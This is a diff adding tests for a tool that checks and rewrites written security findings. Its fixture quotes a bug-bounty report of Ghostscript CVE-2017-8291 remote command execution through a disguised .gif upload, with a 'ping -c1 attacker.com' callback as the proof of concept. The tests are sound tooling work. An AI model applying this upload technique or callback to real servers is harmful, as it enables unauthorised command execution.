@@ -6,6 +6,7 @@ import { PassThrough } from 'node:stream';
 import type { IncomingMessage, ServerResponse } from 'node:http';
 import test from 'node:test';
 import { analyzeDraft, evaluateShipGate } from '../src/engine.ts';
+import { applyResolutionsToDraft } from '../src/patcher.ts';
 import { formatPrReceiptFooter, saveReceipt, verifyReceiptForText } from '../src/receipts.ts';
 import { handleUiRequest } from '../src/ui-server.ts';
 import { validateAnswer } from '../src/validator.ts';
@@ -112,4 +113,91 @@ test('local UI request handler serves HTML and analyzes drafts', async () => {
   const data = JSON.parse(res.body) as { tells: unknown[]; claims: unknown[] };
   assert.ok(data.tells.length >= 2);
   assert.ok(data.claims.length >= 1);
+});
+
+test('HackerOne Basecamp CVE-2017-8291 finding has zero false tells, flags CVE/RCE claims, and passes once defended', async () => {
+  const h1Finding = [
+    "A critical flaw in Basecamp's profile image upload function leads to remote command execution. Images are converted on the server side, but not only image files but also PostScript/EPS files are accepted (if renamed to .gif). This is probably due to ImageMagick / GraphicsMagick being used for image conversion, which calls a PostScript interpreter (Ghostscript) if the input file starts with '%!'. The used Ghostscript version however has a security bug (CVE-2017-8291) leading to remote command execution.",
+    "/Proof of concept/: Upload the attached rce.gif file as profile image (change the `ping -c1 attacker.com' to some other shell command).",
+    '/Mitigation/: Upgrade Ghostscript; also, before processing uploaded images make sure they are real image files (e.g. based on magic header)',
+    'Impact',
+    'Gain a remote shell; from here start exploitation/privilege escalation',
+  ].join('\n');
+
+  const analysis = await analyzeDraft(h1Finding, { profile: 'finding' });
+  assert.equal(analysis.tells.length, 0);
+  assert.equal(analysis.bloat.length, 0);
+  assert.ok(analysis.claims.length >= 2);
+  assert.equal(analysis.groundedSpecifics.passed, true);
+
+  const resolutions = analysis.claims.map((c) => ({
+    claimId: c.id,
+    claimText: c.text,
+    resolution: 'woven' as const,
+    answer: 'Verified ping -c1 callback from target server using rce.gif upload.',
+  }));
+  const report = evaluateShipGate(h1Finding, analysis, resolutions);
+  assert.equal(report.passed, true);
+});
+
+test('applyResolutionsToDraft and /api/gate update final patchedText from Stage B choices and custom edits', async () => {
+  const h1Finding = [
+    "A critical flaw in Basecamp's profile image upload function leads to remote command execution. The used Ghostscript version however has a security bug (CVE-2017-8291) leading to remote command execution.",
+    "/Proof of concept/: Upload the attached rce.gif file as profile image (change the `ping -c1 attacker.com' to some other shell command).",
+    'Gain a remote shell; from here start exploitation/privilege escalation',
+  ].join('\n');
+
+  const analysis = await analyzeDraft(h1Finding, { profile: 'finding' });
+  const impactClaim = analysis.claims.find((c) => c.text.includes('privilege escalation'));
+  const cveClaim = analysis.claims.find((c) => c.text.includes('CVE-2017-8291'));
+  assert.ok(impactClaim && cveClaim);
+
+  const resolutions = analysis.claims.map((c) => {
+    if (c.id === cveClaim.id) {
+      return {
+        claimId: c.id,
+        claimText: c.text,
+        resolution: 'woven' as const,
+        answer: 'Mark CVE/version as inferred from behavior',
+      };
+    }
+    if (c.id === impactClaim.id) {
+      return {
+        claimId: c.id,
+        claimText: c.text,
+        resolution: 'woven' as const,
+        answer: 'Note privilege escalation/shell as theoretical next step',
+      };
+    }
+    return {
+      claimId: c.id,
+      claimText: c.text,
+      resolution: 'waived' as const,
+      answer: 'Confirmed RCE via ping -c1 PoC.',
+    };
+  });
+
+  const gateRes = await invokeUi('POST', '/api/gate', {
+    text: h1Finding,
+    analysis,
+    resolutions,
+  });
+  assert.equal(gateRes.status, 200);
+  const gateData = JSON.parse(gateRes.body) as { passed: boolean; patchedText: string };
+  assert.equal(gateData.passed, true);
+  assert.notEqual(gateData.patchedText, h1Finding);
+  assert.ok(gateData.patchedText.includes('inferred from observed behavior'));
+  assert.ok(gateData.patchedText.includes('further exploitation or privilege escalation was not tested'));
+
+  const customPatched = applyResolutionsToDraft(h1Finding, analysis.claims, [
+    {
+      claimId: impactClaim.id,
+      claimText: impactClaim.text,
+      resolution: 'woven',
+      answer: 'Confirmed ping -c1 callback; privilege escalation not tested.',
+      updatedText: 'Confirmed ping -c1 callback; privilege escalation not tested.',
+    },
+  ]);
+  assert.ok(customPatched.includes('Confirmed ping -c1 callback; privilege escalation not tested.'));
+  assert.equal(customPatched.includes('from here start exploitation/privilege escalation'), false);
 });
